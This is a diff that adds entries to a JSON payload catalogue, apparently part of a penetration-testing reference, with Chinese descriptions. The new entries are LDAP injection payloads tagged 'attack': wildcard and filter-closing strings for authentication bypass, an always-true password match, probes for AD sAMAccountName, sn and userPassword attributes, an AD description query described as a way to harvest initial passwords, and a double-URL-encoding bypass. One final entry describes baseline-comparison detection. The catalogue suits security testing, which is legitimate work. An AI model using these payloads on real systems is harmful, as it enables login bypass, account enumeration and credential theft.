@@ -135,6 +135,136 @@
       "vars": [],
       "risk": "low",
       "source": "RFC 4515"
+    },
+    {
+      "id": "ldap-user-star",
+      "title": "单通配符用户名",
+      "category": "认证绕过",
+      "code": "*",
+      "desc": "用单一通配符替换用户名，很多过滤器会把 (uid=*) 视为匹配任意条目。",
+      "tags": [
+        "ldap",
+        "wildcard"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-user-star-close",
+      "title": "闭合过滤器追加条件",
+      "category": "认证绕过",
+      "code": "*)(uid=*",
+      "desc": "先闭合原过滤器再追加新的匹配条件，简单拼接场景可直接命中。",
+      "tags": [
+        "ldap",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-auth-any-pass",
+      "title": "任意密码匹配",
+      "category": "认证绕过",
+      "code": "admin)(&(objectClass=*)(|(password=*))",
+      "desc": "在用户名后拼入恒真条件，让密码部分匹配任意值，需按实际属性名调整。",
+      "tags": [
+        "ldap",
+        "login",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-ad-samaccount",
+      "title": "AD sAMAccountName 探测",
+      "category": "信息探测",
+      "code": "admin)(|(sAMAccountName=*",
+      "desc": "AD 环境常用 sAMAccountName 作为登录属性，注入其通配条件可探测账号存在性。",
+      "tags": [
+        "ldap",
+        "ad",
+        "enum"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-attr-sn",
+      "title": "姓氏属性探测",
+      "category": "信息探测",
+      "code": "admin)(|(sn=*",
+      "desc": "针对 sn（姓氏）属性做通配匹配，验证过滤器是否拼接了可注入字段。",
+      "tags": [
+        "ldap",
+        "enum"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-ad-description",
+      "title": "AD description 字段枚举",
+      "category": "信息探测",
+      "code": "(&(objectCategory=person)(objectClass=user)(description=*))",
+      "desc": "部分 AD 环境把初始密码写在 description，先确认该字段是否可读，再逐个取值。",
+      "tags": [
+        "ldap",
+        "ad",
+        "enum"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-double-encode",
+      "title": "双重 URL 编码",
+      "category": "绕过技巧",
+      "code": "%2528%257C%2528uid%253Dadmin%2529%2529",
+      "desc": "对已编码的过滤器再做一次 URL 编码，绕过只解码一层的防护逻辑。",
+      "tags": [
+        "ldap",
+        "encode",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-userpassword-probe",
+      "title": "userPassword 属性探测",
+      "category": "盲注与带外",
+      "code": "admin)(|(userPassword=*",
+      "desc": "对 userPassword 做存在性判断，从错误信息或响应差异推断字段是否可读。",
+      "tags": [
+        "ldap",
+        "blind"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "ldap-detect-baseline",
+      "title": "基线对比检测",
+      "category": "检测思路",
+      "code": "同一用户名分别提交正常密码与注入过滤器，对比错误信息、响应时间与状态码",
+      "desc": "先建立正常请求的基线，再观察注入后的差异，避免把正常报错误判为漏洞。",
+      "tags": [
+        "ldap",
+        "detect"
+      ],
+      "vars": [],
+      "risk": "safe",
+      "source": "公开资料"
     }
   ]
 }
